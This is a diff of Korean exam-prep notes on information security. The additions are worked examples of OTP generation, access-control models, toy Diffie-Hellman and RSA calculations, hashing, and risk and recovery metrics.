 <h2>인증, 접근통제, 키 분배, 전자서명</h2>
 <p class="where">출제기준 4과목 정보보안일반, 보안요소 기술(인증, 접근통제, 키 분배 프로토콜, 디지털서명)</p>
+<p class="gist">인증은 <b>무엇으로 증명하는가</b>(지식, 소유, 존재)를, 접근통제는 <b>누가 권한을 정하는가</b>(DAC, MAC, RBAC)를 물어요. 키 분배와 전자서명은 작은 수로 한 번 계산해 보면 구조가 보여요.</p>
+
 <h3>인증</h3>
 <ul>
 <li>인증 요소는 지식(비밀번호), 소유(OTP, 보안 토큰), 존재(생체), 위치예요. 둘 이상을 섞으면 다중 인증(MFA)이에요.</li>
@@ -359,6 +853,38 @@
 <li>SSO는 한 번 인증으로 여러 서비스를 써요. Kerberos, SAML, OAuth와 OIDC가 쓰여요. FIDO는 공개키로 비밀번호 없이 인증해요(패스키).</li>
 <li>메시지 인증은 MAC과 전자서명으로 해요. 디바이스 인증은 인증서, 802.1X, TPM으로 단말을 확인해요.</li>
 </ul>
+<figure class="ex">
+<figcaption>OTP 여섯 자리는 어떻게 나오나</figcaption>
+<pre class="run" data-tool="Python">import hmac, hashlib, struct
+def hotp(key, counter, digits=6):
+    h = hmac.new(key, struct.pack("&gt;Q", counter), hashlib.sha1).digest()
+    o = h[-1] &amp; 15
+    return str((struct.unpack("&gt;I", h[o:o+4])[0] &amp; 0x7fffffff) % 10**digits).zfill(digits)
+k = b"12345678901234567890"          <span class="c"># 서버와 앱이 나눠 가진 비밀</span>
+print("HOTP counter 0..2:", [hotp(k, i) for i in range(3)])
+print("TOTP t=59 :", hotp(k, 59 // 30, 8))
+print("same 30s window:", hotp(k, 60 // 30) == hotp(k, 89 // 30), "next window differs:", hotp(k, 89 // 30) != hotp(k, 90 // 30))
+<samp>HOTP counter 0..2: ['755224', '287082', '359152']
+TOTP t=59 : 94287082
+same 30s window: True next window differs: True</samp></pre>
+<p>RFC 4226과 RFC 6238 문서에 실린 시험 값과 일치해요(HOTP 첫 값 755224, 시간 59초의 8자리 값 94287082). HOTP는 비밀과 <b>카운터</b>를 HMAC해서 숫자로 줄여요. 버튼을 누를 때마다 카운터가 올라가요. TOTP는 카운터 자리에 <b>시간을 30초로 나눈 몫</b>을 넣어요. 같은 30초 안에서는 같은 숫자가 나오고 다음 30초가 되면 바뀌어요. 서버와 앱이 시계가 맞아야 하고 한 번 쓴 코드는 재사용을 막아요. 챌린지와 응답 방식은 서버가 난수를 주고 클라이언트가 비밀과 섞은 해시로 답해서 재전송 공격을 막아요.</p>
+</figure>
+<figure class="ex">
+<figcaption>문턱을 올리면 FAR이 내려가고 FRR이 올라가요</figcaption>
+<table class="grid"><tbody>
+<tr><th>본인 10명</th><td>0.55</td><td>0.6</td><td>0.65</td><td>0.7</td><td>0.75</td><td>0.8</td><td>0.85</td><td>0.9</td><td>0.92</td><td>0.95</td></tr>
+<tr><th>타인 10명</th><td>0.1</td><td>0.2</td><td>0.3</td><td>0.35</td><td>0.4</td><td>0.45</td><td>0.5</td><td>0.58</td><td>0.62</td><td>0.7</td></tr>
+</tbody></table>
+<div class="tbl"><table>
+<thead><tr><th>문턱</th><th>통과한 타인 (FAR)</th><th>거부된 본인 (FRR)</th></tr></thead>
+<tbody>
+<tr><td>0.5</td><td>4명 (0.4)</td><td>0명 (0)</td></tr>
+<tr><td>0.6</td><td class="hit">2명 (0.2)</td><td class="hit">1명 (0.1)</td></tr>
+<tr><td>0.7</td><td class="hit">1명 (0.1)</td><td class="hit">3명 (0.3)</td></tr>
+<tr><td>0.8</td><td>0명 (0)</td><td>5명 (0.5)</td></tr>
+</tbody></table></div>
+<p>점수가 문턱 이상이면 통과시켜요. 문턱 0.5에서는 타인 10명 중 4명이 통과해서 FAR(타인 수락)이 0.4이고 본인은 모두 통과해서 FRR(본인 거부)이 0이에요. 문턱을 0.8까지 올리면 FAR은 0이 되지만 본인 절반을 거부해요. 두 값이 같아지는 점이 EER이에요. 0.6에서는 FAR이 더 크고 0.7에서는 FRR이 더 커서 EER은 0.6과 0.7 사이에 있어요. 엄격하게 할수록 안전하지만 불편해져요.</p>
+</figure>
 
 <h3>접근통제</h3>
 <div class="tbl"><table>
@@ -368,6 +894,28 @@
 <tr><th>MAC(강제적)</th><td>시스템이 보안 등급(레이블)으로 통제해요. 군사용. 소유자도 못 바꿔요</td></tr>
 <tr><th>RBAC(역할 기반)</th><td>사용자에게 역할을 주고 역할에 권한을 붙여요. 인사 이동에 강해요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>같은 행렬을 열로 읽으면 ACL이고 행으로 읽으면 capability예요</figcaption>
+<div class="tbl"><table>
+<thead><tr><th></th><th>파일A</th><th>파일B</th><th>프린터</th></tr></thead>
+<tbody>
+<tr><th>kim</th><td class="hit">읽기, 쓰기</td><td>읽기</td><td>쓰기</td></tr>
+<tr><th>lee</th><td>읽기</td><td class="hit">읽기, 쓰기</td><td>-</td></tr>
+</tbody></table></div>
+<p>열 하나, 예를 들어 파일A의 열을 보면 "kim은 읽기와 쓰기, lee는 읽기"라는 허용 주체의 목록이에요. 이게 객체에 붙는 ACL이에요. 행 하나, 예를 들어 kim의 행은 "파일A 읽기와 쓰기, 파일B 읽기, 프린터 쓰기"라는 주체가 가진 권한 목록이고 이게 capability예요. 권한을 소유자가 정하면 DAC, 시스템이 보안 등급으로 정하면 MAC, 역할에 붙이면 RBAC예요.</p>
+</figure>
+<figure class="ex">
+<figcaption>Bell-LaPadula와 Biba의 규칙을 등급으로 따져 보기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>상황 (기밀 &gt; 일반)</th><th>Bell-LaPadula(기밀성)</th><th>Biba(무결성)</th></tr></thead>
+<tbody>
+<tr><td>일반 등급 사용자가 기밀 문서를 읽기</td><td class="hit">금지(위로 읽기 금지)</td><td>허용</td></tr>
+<tr><td>기밀 등급 사용자가 일반 문서에 쓰기</td><td class="hit">금지(아래로 쓰기 금지)</td><td>허용</td></tr>
+<tr><td>일반 등급 사용자가 기밀 문서에 쓰기</td><td>허용</td><td class="hit">금지(위로 쓰기 금지)</td></tr>
+<tr><td>기밀 등급 사용자가 일반 문서를 읽기</td><td>허용</td><td class="hit">금지(아래로 읽기 금지)</td></tr>
+</tbody></table></div>
+<p>Bell-LaPadula는 기밀 정보가 낮은 등급으로 새지 않게 막아요. 그래서 위로 읽기와 아래로 쓰기를 막아요. Biba는 낮은 등급의 믿지 못할 정보가 높은 등급을 오염시키지 않게 막아서 규칙이 정반대예요.</p>
+</figure>
 <ul>
 <li>접근통제 행렬에서 열 단위로 객체마다 허용 주체를 적은 것이 ACL, 행 단위로 주체마다 가진 권한을 적은 것이 capability예요.</li>
 <li>Bell-LaPadula는 기밀성 모델이에요. 위로 읽기 금지(no read up)와 아래로 쓰기 금지(no write down)예요. Biba는 무결성 모델이라 반대로 아래로 읽기 금지와 위로 쓰기 금지예요. Clark-Wilson은 무결성을 위해 인가된 절차(트랜잭션)로만 데이터를 바꾸고 직무를 분리해요. Chinese Wall은 이해가 충돌하는 회사 정보를 한 사람이 못 보게 해요.</li>
@@ -380,6 +928,26 @@
 <li>Diffie-Hellman은 이산대수 문제로 공개 채널에서 같은 비밀 값을 합의해요. 상대 인증이 없어서 중간자 공격에 약해요. 인증서로 상대를 확인해서 보완해요.</li>
 <li>실제 통신은 공개키로 세션 키를 교환하고 이후 데이터는 대칭키로 암호화하는 하이브리드 방식이에요. 임시 키를 쓰는 (EC)DHE는 순방향 비밀성을 줘요.</li>
 </ul>
+<figure class="ex">
+<figcaption>Diffie-Hellman을 작은 수로 해 보기</figcaption>
+<pre class="run" data-tool="Python">p, g = 23, 5             <span class="c"># 공개된 값</span>
+a, b = 6, 15             <span class="c"># 각자 숨기는 비밀</span>
+A, B = pow(g, a, p), pow(g, b, p)
+print("A =", A, "B =", B)
+print("Alice key", pow(B, a, p), "Bob key", pow(A, b, p))
+m = 13                   <span class="c"># 중간자의 비밀</span>
+print("Mallory shares: with Alice", pow(A, m, p), "with Bob", pow(B, m, p))
+<samp>A = 8 B = 19
+Alice key 2 Bob key 2
+Mallory shares: with Alice 18 with Bob 7</samp></pre>
+<ol class="steps">
+<li>Alice가 A = 5<sup>6</sup> mod 23 = 8을 보내고 Bob이 B = 5<sup>15</sup> mod 23 = 19를 보내요. 둘은 공개 채널로 지나가요.</li>
+<li>Alice는 B<sup>a</sup> = 19<sup>6</sup> mod 23 = 2를 계산해요. Bob은 A<sup>b</sup> = 8<sup>15</sup> mod 23 = 2를 계산해요. 같은 키 2가 돼요.</li>
+<li>도청자는 p, g, A, B를 알아도 a나 b를 구하려면 이산대수 문제를 풀어야 해요. p가 작아서 쉽게 풀리지만 실제로는 2048비트 이상을 써요.</li>
+<li>중간자 Mallory가 둘 사이에서 A와 B를 자기 값으로 바꿔 끼우면 Alice와는 18, Bob과는 7이라는 서로 다른 키를 각각 나눠 가져요. 둘은 모르고 Mallory가 중계해요.</li>
+</ol>
+<p>DH에는 상대가 진짜인지 확인하는 단계가 없어서 중간자 공격이 통해요. 인증서와 전자서명으로 상대를 확인하면 막혀요.</p>
+</figure>
 
 <h3>전자서명과 PKI</h3>
 <ul>
@@ -389,6 +957,30 @@
 <li>PKI 구조는 계층형(루트 CA가 하위 CA를 보증), 네트워크형(CA끼리 상호 인증), 복합형이에요. RA는 신원 확인을 맡아요.</li>
 <li>은닉 서명은 서명자가 내용을 모른 채 서명해서 전자화폐의 익명성에 써요. 이중 서명은 SET에서 두 정보를 따로 보호해요.</li>
 </ul>
+<figure class="ex">
+<figcaption>서명하고 검증하는 순서</figcaption>
+<ol class="steps">
+<li>서명자가 메시지의 해시를 계산해요.</li>
+<li>그 해시를 서명자의 <b>개인키</b>로 암호화해서 서명을 만들어요.</li>
+<li>메시지와 서명을 함께 보내요.</li>
+<li>검증자가 서명을 서명자의 <b>공개키</b>로 풀어서 얻은 해시와 직접 계산한 메시지 해시를 비교해요.</li>
+<li>같으면 위조되지 않았고 서명자가 한 것이 맞아요.</li>
+</ol>
+<p>메시지가 한 글자라도 바뀌면 해시가 달라져서 비교가 실패해요. 개인키는 서명자만 가지고 있어서 부인방지가 돼요. 암호화는 공개키로 하고 개인키로 푸는 것과 방향이 반대예요. 작은 수로 RSA 서명을 직접 계산하는 풀이는 8단원에 있어요.</p>
+</figure>
+<figure class="ex">
+<figcaption>인증서 한 장에 담긴 것</figcaption>
+<pre class="run" data-tool="X.509 v3 인증서(요약)">Version: 3
+Serial Number: 0x4f2a...
+Signature Algorithm: sha256WithRSAEncryption
+Issuer: C=KR, O=Example CA, CN=Example Root CA
+Validity: Not Before: 2026-01-01   Not After: 2027-01-01
+Subject: CN=www.example.com
+Subject Public Key Info: RSA 2048 bit
+Extensions: ...
+Signature: (Issuer CA의 개인키로 한 서명)</pre>
+<p>브라우저는 <code>Issuer</code>의 공개키로 맨 아래 서명을 확인하고 <code>Subject</code>가 접속한 도메인과 같은지, 유효 기간 안인지 점검해요. 폐지 여부는 CRL(목록 전체를 주기적으로 내려받음)이나 OCSP(이 인증서 하나의 상태를 실시간으로 물음)로 확인해요.</p><!-- 확인: 손으로 만든 예예요. -->
+</figure>
 <div class="mix"><h4>헷갈리는 것</h4>
 <ul>
 <li>Bell-LaPadula는 기밀성이고 Biba는 무결성이에요. 규칙이 서로 반대예요.</li>
@@ -403,12 +995,35 @@
 <section id="k8">
 <h2>암호학, 해시, 최신 동향</h2>
 <p class="where">출제기준 4과목 정보보안일반, 암호학(암호 알고리즘, 해시함수), 최신 보안 동향</p>
+<p class="gist">암호 문제는 <b>어떤 키로 무엇을 하는지</b>를 따져요. 암호화는 받는 사람의 공개키, 서명은 보내는 사람의 개인키예요. RSA와 DH는 작은 수로 한 번 계산해 두면 공식이 잊히지 않아요.</p>
+
 <h3>기본 개념과 공격</h3>
 <ul>
 <li>대칭키는 암호화와 복호화에 같은 키를 쓰고 빠르고 키 분배가 어려워요. 공개키는 키 쌍을 쓰고 느리지만 키 분배와 서명에 알맞아요.</li>
 <li>고전 암호는 치환(시저, 비제네르)과 전치예요. 샤논은 혼돈(키와 암호문 관계를 복잡하게)과 확산(평문 한 비트가 암호문 여러 곳에 퍼지게)을 설계 원칙으로 줬어요. 일회용 패드는 키가 메시지만큼 길고 한 번만 쓰면 이론상 완전한 비밀성을 줘요.</li>
 <li>공격은 암호문 단독, 기지 평문, 선택 평문, 선택 암호문 순으로 공격자의 능력이 커져요. DES에는 차분 분석과 선형 분석, 해시에는 생일 공격(n비트 해시의 충돌을 약 2<sup>n/2</sup>번에 찾아요)이 알려져 있어요.</li>
 </ul>
+<figure class="ex">
+<figcaption>시저 암호와 XOR로 보는 치환과 대칭키</figcaption>
+<pre class="run" data-tool="Python">def caesar(s, k): return "".join(chr((ord(c) - 65 + k) % 26 + 65) for c in s)
+print(caesar("ATTACK", 3), caesar("DWWDFN", -3))
+p, k = 0b1011, 0b0110
+print(bin(p ^ k), bin((p ^ k) ^ k))
+<samp>DWWDFN ATTACK
+0b1101 0b1011</samp></pre>
+<p>글자를 3칸 밀면 ATTACK이 DWWDFN이 되고 -3칸이면 돌아와요. 키가 3 하나뿐이라서 26가지만 시도하면 깨져요. XOR은 같은 키로 두 번 하면 원래대로 돌아와요. 암호화와 복호화에 같은 키를 쓰는 대칭키의 가장 작은 모양이에요. 키가 메시지만큼 길고 한 번만 쓰는 XOR이 일회용 패드예요.</p>
+</figure>
+<figure class="ex">
+<figcaption>생일 공격으로 필요한 시도 횟수</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>해시 길이</th><th>예</th><th>충돌을 찾는 시도</th></tr></thead>
+<tbody>
+<tr><td>128비트</td><td>MD5</td><td>약 2<sup>64</sup>번</td></tr>
+<tr><td>160비트</td><td>SHA-1</td><td>약 2<sup>80</sup>번</td></tr>
+<tr><td>256비트</td><td>SHA-256</td><td>약 2<sup>128</sup>번</td></tr>
+</tbody></table></div>
+<p>n비트 해시의 충돌은 2<sup>n/2</sup>번 정도 시도하면 찾아요. 같은 값을 정해 놓고 찾는 약한 충돌 저항은 2<sup>n</sup>이 필요하고 아무 쌍이나 찾는 강한 충돌 저항은 2<sup>n/2</sup>이에요. 그래서 해시 길이를 두 배로 잡아야 키 길이와 같은 강도를 내요.</p>
+</figure>
 
 <h3>대칭키 알고리즘</h3>
 <div class="tbl"><table>
@@ -423,15 +1038,58 @@
 <tr><th>LEA</th><td>블록 128비트, 키 128, 192, 256비트, 라운드 24, 28, 32. 경량 암호</td></tr>
 <tr><th>RC4</th><td>스트림 암호. 약점이 많아 쓰지 않아요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>ECB는 같은 평문 블록이 같은 암호문이 돼요</figcaption>
+<pre class="run" data-tool="평문(16바이트 블록 4개)과 암호문 모양">평문   : [PAYMENT-0001....][PAYMENT-0001....][PAYMENT-0002....][PAYMENT-0001....]
+ECB    : [ 3f a1 .. 9c ][ 3f a1 .. 9c ][ 77 0e .. d4 ][ 3f a1 .. 9c ]
+CBC    : [ 5b 02 .. e1 ][ c9 77 .. 3a ][ 12 f0 .. 8b ][ a4 6d .. 20 ]</pre>
+<p>ECB에서는 1, 2, 4번 블록이 같은 평문이라서 암호문도 같고 공격자가 어떤 블록이 반복되는지 알아요. CBC는 앞 블록의 암호문을 XOR하고 첫 블록은 IV를 쓰기 때문에 같은 평문도 다르게 나와요. CTR은 카운터를 암호화한 값으로 XOR해서 블록을 병렬로 처리해요.</p><!-- 확인: 손으로 만든 예예요. -->
+</figure>
 <ul>
 <li>운영 모드: ECB는 같은 평문 블록이 같은 암호문이 돼서 패턴이 드러나요. CBC는 이전 암호문과 XOR하고 IV가 필요해요. CFB와 OFB는 블록 암호를 스트림처럼 쓰고 CTR은 카운터를 암호화해서 병렬 처리가 돼요. GCM은 CTR에 인증을 더한 인증 암호예요.</li>
 </ul>
 
 <h3>공개키 알고리즘</h3>
 <ul>
-<li>RSA는 큰 두 소수의 곱 <code>n = p × q</code>를 인수분해하기 어려운 문제에 기반해요. 공개키 (e, n), 개인키 d는 <code>e × d ≡ 1 (mod φ(n))</code>, 암호화 <code>c = m<sup>e</sup> mod n</code>, 복호화 <code>m = c<sup>d</sup> mod n</code>이에요. 현재 2048비트 이상을 써요.</li>
-<li>ElGamal, DSA, Diffie-Hellman은 이산대수 문제에 기반해요. ECC는 타원곡선 위의 이산대수라서 더 짧은 키로 같은 강도를 내요. ECC 256비트가 RSA 3072비트 정도예요. Rabin은 인수분해에 기반해요.</li>
+<li>RSA의 안전성은 큰 두 소수의 곱 n = p × q를 인수분해하기 어렵다는 데서 나와요. 공개키 (e, n), 개인키 d는 <code>e × d ≡ 1 (mod φ(n))</code>이고 암호화는 <code>c = m<sup>e</sup> mod n</code>, 복호화는 <code>m = c<sup>d</sup> mod n</code>이에요. 지금은 2048비트 이상을 써요.</li>
+<li>ElGamal, DSA, Diffie-Hellman은 이산대수 문제가 어렵다는 점을 써요. ECC는 타원곡선 위의 이산대수라서 더 짧은 키로 같은 강도를 내고 256비트가 RSA 3072비트 정도예요. Rabin은 인수분해가 어렵다는 점을 써요.</li>
 </ul>
+<figure class="ex">
+<figcaption>RSA를 p=61, q=53으로 처음부터 끝까지 계산하기</figcaption>
+<pre class="run" data-tool="Python">p, q = 61, 53
+n = p * q
+phi = (p - 1) * (q - 1)
+e = 17
+d = pow(e, -1, phi)
+print("n", n, "phi", phi, "d", d)
+m = 65
+c = pow(m, e, n)
+print("encrypt", c, "decrypt", pow(c, d, n))
+s = pow(m, d, n)
+print("signature", s, "verify", pow(s, e, n))
+<samp>n 3233 phi 3120 d 2753
+encrypt 2790 decrypt 65
+signature 588 verify 65</samp></pre>
+<ol class="steps">
+<li>n = 61 × 53 = 3233, φ(n) = 60 × 52 = 3120이에요.</li>
+<li>e = 17은 3120과 서로소라서 쓸 수 있어요(공통 약수가 1뿐).</li>
+<li>e × d ≡ 1 (mod 3120)을 만족하는 d = 2753이에요. 17 × 2753 = 46801 = 15 × 3120 + 1이에요.</li>
+<li>공개키는 (17, 3233), 개인키는 2753이에요. 평문 m = 65를 암호화하면 65<sup>17</sup> mod 3233 = 2790이고 개인키로 2790<sup>2753</sup> mod 3233을 계산하면 65로 돌아와요.</li>
+<li>서명은 방향이 반대예요. 개인키로 65<sup>2753</sup> mod 3233 = 588을 만들고 공개키로 588<sup>17</sup> mod 3233 = 65를 확인해요.</li>
+</ol>
+<p>시험에서는 mod 계산을 손으로 줄여서 풀어요. 핵심은 방향이에요. 기밀성은 받는 사람의 공개키로 암호화하고 부인방지는 보내는 사람의 개인키로 서명해요. 실제로는 p와 q가 1024비트 이상이라서 n에서 p, q를 되찾지 못해요.</p>
+</figure>
+<figure class="ex">
+<figcaption>키 길이로 따지는 강도</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>같은 강도(대략)</th><th>대칭키</th><th>RSA, DH</th><th>ECC</th></tr></thead>
+<tbody>
+<tr><td>112비트</td><td>3DES</td><td class="hit">2048비트</td><td>224비트</td></tr>
+<tr><td>128비트</td><td>AES-128</td><td>3072비트</td><td class="hit">256비트</td></tr>
+<tr><td>256비트</td><td>AES-256</td><td>15360비트</td><td>512비트</td></tr>
+</tbody></table></div>
+<p>이 값은 암기용 근사치예요. 같은 강도를 내려면 ECC가 RSA보다 훨씬 짧은 키로 충분해서 휴대폰 같은 곳에 알맞아요. DH 계산 풀이는 7단원에 있어요.</p>
+</figure>
 
 <h3>해시와 MAC, 블록체인</h3>
 <ul>
@@ -440,12 +1098,52 @@
 <li>MAC은 비밀키를 섞은 해시로 무결성과 메시지 인증을 줘요. HMAC은 <code>H((K ⊕ opad) ‖ H((K ⊕ ipad) ‖ m))</code>이에요. 키를 둘이 나눠 가져서 부인방지는 못 줘요. 전자서명은 부인방지를 줘요.</li>
 <li>블록체인은 블록이 이전 블록의 해시를 가져서 사슬이 돼요. 머클 트리로 거래를 묶고 작업증명(PoW)은 해시 값이 목표보다 작아지는 nonce를 찾는 일이에요. 이미 이어진 블록을 바꾸려면 뒤 블록의 작업을 모두 다시 해야 해서 위변조가 어려워요.</li>
 </ul>
+<figure class="ex">
+<figcaption>해시는 한 글자만 달라도 완전히 달라져요</figcaption>
+<pre class="run" data-tool="Python">import hashlib, hmac
+a = hashlib.sha256(b"hello").hexdigest()
+b = hashlib.sha256(b"hellp").hexdigest()
+print(a[:16], b[:16])
+diff = bin(int(a, 16) ^ int(b, 16)).count("1")
+print("different bits:", diff, "of 256")
+for name in ("md5", "sha1", "sha256", "sha512"):
+    print(name, hashlib.new(name, b"a").digest_size * 8, "bit")
+print("hmac", hmac.new(b"key", b"msg", hashlib.sha256).hexdigest()[:16])
+<samp>2cf24dba5fb0a30e fdd7585e08c4e2af
+different bits: 131 of 256
+md5 128 bit
+sha1 160 bit
+sha256 256 bit
+sha512 512 bit
+hmac 2d93cbc1be167bcb</samp></pre>
+<p>입력의 글자 하나(o가 p로)만 바꿔도 출력의 약 절반인 256비트 중 131비트가 달라져요. 이 성질이 눈사태 효과예요. 출력 길이는 입력과 상관없이 고정이에요. HMAC은 해시에 비밀키를 섞은 것이라서 같은 메시지라도 키가 다르면 값이 달라요. 검증하는 쪽도 같은 키를 갖고 있으니 부인방지는 못 줘요.</p>
+</figure>
+<figure class="ex">
+<figcaption>해시를 사슬로 이으면 블록체인이에요</figcaption>
+<ol class="steps">
+<li>블록 1은 거래 내용과 이전 블록의 해시를 넣고 자기 해시를 계산해요.</li>
+<li>블록 2에는 블록 1의 해시가 들어가요. 블록 1의 거래를 한 글자만 고쳐도 블록 1의 해시가 달라져요.</li>
+<li>그러면 블록 2에 적힌 이전 해시와 맞지 않아서 어긋난 곳이 드러나요. 맞추려면 블록 2, 3, 4를 모두 다시 계산해야 해요.</li>
+</ol>
+<p>작업증명(PoW)은 해시 값이 목표보다 작아지도록 nonce를 바꿔 가며 계산하는 일이에요. 한 블록을 위조하려면 이후 블록의 작업을 전부 다시 해야 해서 사실상 불가능해요. 거래들은 머클 트리로 묶어 루트 해시 하나로 대표해요.</p>
+</figure>
 
 <h3>최신 동향</h3>
 <ul>
 <li>양자 컴퓨터는 Shor 알고리즘으로 RSA와 ECC를 깨요. Grover 알고리즘은 대칭키 탐색을 제곱근 속도로 줄여서 AES-256과 같이 키를 늘리면 버텨요. 그래서 양자내성암호(PQC)를 표준화해요. NIST는 2024년에 FIPS 203(ML-KEM, 키 캡슐화), FIPS 204(ML-DSA, 서명), FIPS 205(SLH-DSA, 서명)를 확정했어요.</li>
 <li>딥페이크는 AI로 만든 가짜 영상이나 음성이에요. 탐지 모델과 콘텐츠 출처 증명(워터마킹, C2PA)으로 대응해요.</li>
 </ul>
+<figure class="ex">
+<figcaption>양자 컴퓨터가 무엇을 얼마나 위협하나</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>알고리즘</th><th>양자 알고리즘</th><th>영향</th><th>대응</th></tr></thead>
+<tbody>
+<tr><td>RSA, DH, ECC</td><td>Shor</td><td class="hit">다항 시간에 풀려서 깨짐</td><td>양자내성암호(ML-KEM, ML-DSA, SLH-DSA)로 교체</td></tr>
+<tr><td>AES 같은 대칭키</td><td>Grover</td><td>탐색이 제곱근으로 줄어 키 강도가 절반이 돼요</td><td>키를 늘려서 AES-256 사용</td></tr>
+<tr><td>해시</td><td>Grover 등</td><td>출력이 절반 강도</td><td>출력 길이를 키움(SHA-256 이상)</td></tr>
+</tbody></table></div>
+<p>AES-128은 양자 컴퓨터에서 약 2<sup>64</sup> 정도의 강도가 되고 AES-256은 2<sup>128</sup>이라서 버텨요. 공개키는 키를 늘려서 해결되지 않고 알고리즘 자체를 바꿔야 해요. 이 대비가 PQC예요.</p>
+</figure>
 <div class="mix"><h4>헷갈리는 것</h4>
 <ul>
 <li>DES 키는 64비트로 쓰지만 실제 키 길이는 56비트예요.</li>
@@ -462,14 +1160,39 @@
 <section id="k9">
 <h2>정보보호 관리, 위험평가, 사고 대응, 인증제도</h2>
 <p class="where">출제기준 5과목 정보보안관리 및 법규, 정보보호 관리, 위험평가, 대책 구현 및 사고대응, 인증제도</p>
+<p class="gist">관리 문제는 <b>숫자 하나를 계산하거나 순서 하나를 고르는</b> 모양이 많아요. ALE는 곱셈 두 번, 백업은 복원에 필요한 묶음 수, 포렌식은 휘발성 순서예요.</p>
+
 <h3>관리와 위험평가</h3>
 <ul>
-<li>정보보호의 목표는 기밀성, 무결성, 가용성이고 인증, 부인방지, 책임 추적성이 더해져요. 관리는 PDCA(계획, 실행, 점검, 개선)로 돌아가요. 정책은 위에서 아래로 정책, 표준, 지침, 절차 순서로 구체화돼요.</li>
-<li>위험은 자산 가치, 위협, 취약점이 합쳐져서 결정돼요. 절차는 자산 식별, 위협과 취약점 파악, 위험 평가, 대책 선정이에요.</li>
-<li>위험 분석 접근법은 베이스라인(표준 점검표), 상세 위험 분석, 복합 접근, 비형식적 접근이에요. 정량적 분석은 숫자로, 정성적 분석은 등급과 의견으로 평가해요(델파이, 시나리오).</li>
-<li>정량 계산: <code>SLE = 자산 가치 × 노출 계수</code>, <code>ALE = SLE × ARO</code>. 자산 1억 원, 노출 계수 30%, 연 발생 횟수 0.5면 SLE 3천만 원, ALE 1천5백만 원이에요.</li>
-<li>위험 처리는 감소(대책 적용), 회피(활동 중단), 전가(보험, 외주), 수용(감수)이에요. 대책을 적용하고 남는 위험이 잔여 위험이에요.</li>
+<li>정보보호의 목표는 기밀성, 무결성, 가용성이고 인증, 부인방지, 책임 추적성이 더해져요. 관리는 PDCA(계획, 실행, 점검, 개선)로 돌아가고 정책은 정책, 표준, 지침, 절차 순서로 구체화돼요.</li>
+<li>위험은 자산 가치, 위협, 취약점이 합쳐져서 정해져요. 절차는 자산 식별, 위협과 취약점 파악, 위험 평가, 대책 선정 순서예요.</li>
+<li>위험 분석 접근법에는 베이스라인(표준 점검표), 상세 위험 분석, 복합 접근, 비형식적 접근이 있어요. 정량적 분석은 숫자로, 정성적 분석은 등급과 의견(델파이, 시나리오)으로 평가해요.</li>
+<li>정량 계산은 <code>SLE = 자산 가치 × 노출 계수</code>와 <code>ALE = SLE × ARO</code>를 써요. 자산 1억 원, 노출 계수 30%, 연 발생 횟수 0.5를 넣으면 SLE 3천만 원, ALE 1천5백만 원이 나와요.</li>
+<li>위험 처리는 감소(대책 적용), 회피(활동 중단), 전가(보험, 외주), 수용(감수) 넷이고 대책을 쓰고 남는 위험을 잔여 위험이라 불러요.</li>
 </ul>
+<figure class="ex">
+<figcaption>대책을 사야 할지 ALE로 따지기</figcaption>
+
+<ol class="steps">
+<li>사고가 한 번 나면 3천만 원을 잃어요(SLE = 1억 원 × 30%).</li>
+<li>1년에 0.5번 일어난다고 보면 ALE는 3천만 원 × 0.5로 1천5백만 원이 나와요.</li>
+<li>연 800만 원짜리 대책으로 발생 횟수가 0.1로 줄면 ALE가 300만 원이 돼요.</li>
+<li>줄어든 손실 1천2백만 원에서 대책 비용 800만 원을 빼면 400만 원 이득이라서 도입할 만해요.</li>
+</ol>
+<p>대책을 쓰고도 남는 300만 원의 위험이 잔여 위험이에요. 이득이 마이너스면 대책을 쓰지 않고 감수하거나 보험으로 전가해요.</p>
+</figure>
+<figure class="ex">
+<figcaption>같은 상황에 위험 처리 네 가지를 붙여 보기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>상황</th><th>처리</th><th>이유</th></tr></thead>
+<tbody>
+<tr><td>서버에 방화벽과 패치 적용</td><td class="hit">감소</td><td>위험을 낮추는 대책을 적용</td></tr>
+<tr><td>위험한 외부 서비스를 아예 안 쓰기로 함</td><td class="hit">회피</td><td>위험이 생기는 활동을 중단</td></tr>
+<tr><td>사이버 보험에 들거나 운영을 외주로 맡김</td><td class="hit">전가</td><td>손실의 책임을 남에게 넘김</td></tr>
+<tr><td>대책 비용이 손실보다 커서 그대로 둠</td><td class="hit">수용</td><td>위험을 알고 감수</td></tr>
+</tbody></table></div>
+<p>정량 분석은 위 ALE처럼 숫자로 계산하고 정성 분석은 등급(상, 중, 하)과 전문가 의견(델파이)으로 평가해요. 숫자를 못 구하는 위험에 정성 분석을 써요.</p>
+</figure>
 
 <h3>대책 구현과 사고 대응</h3>
 <ul>
@@ -478,6 +1201,35 @@
 <li>사고 대응은 준비, 탐지와 분석, 격리와 제거와 복구, 사후 활동 순서예요.</li>
 <li>디지털 포렌식 원칙은 정당성, 재현성, 연계 보관성(chain of custody), 무결성, 신속성이에요. 휘발성이 높은 것부터 수집해요. 레지스터와 캐시, 메모리, 네트워크 상태와 프로세스, 디스크, 로그와 백업 순서예요. 원본은 쓰기 방지 장치로 보호하고 복제본의 해시 값으로 무결성을 증명해요.</li>
 </ul>
+<figure class="ex">
+<figcaption>장애 시나리오로 RTO와 RPO 구분하기</figcaption>
+<pre class="run" data-tool="시나리오(손으로 만든 예)">매일 02:00 전체 백업, 13:00 DB 서버 고장, 15:30 서비스 재개
+목표: RTO 2시간, RPO 4시간</pre>
+<div class="tbl"><table>
+<thead><tr><th>항목</th><th>실제</th><th>목표</th><th>판정</th></tr></thead>
+<tbody>
+<tr><td>복구 시간(13:00 ~ 15:30)</td><td>2시간 30분</td><td>RTO 2시간</td><td class="hit">초과</td></tr>
+<tr><td>데이터 손실(02:00 ~ 13:00 사이 입력분)</td><td>최대 11시간</td><td>RPO 4시간</td><td class="hit">초과</td></tr>
+</tbody></table></div>
+<p>RTO는 서비스가 멈춘 시간의 한도이고 RPO는 되돌아가도 되는 데이터 시점의 한도예요. RPO 4시간을 지키려면 백업을 4시간마다 하거나 로그를 실시간으로 복제해야 해요. RTO를 줄이려면 대기 시스템이 있는 핫 사이트, 웜 사이트처럼 복구 센터를 준비해요.</p>
+</figure>
+<figure class="ex">
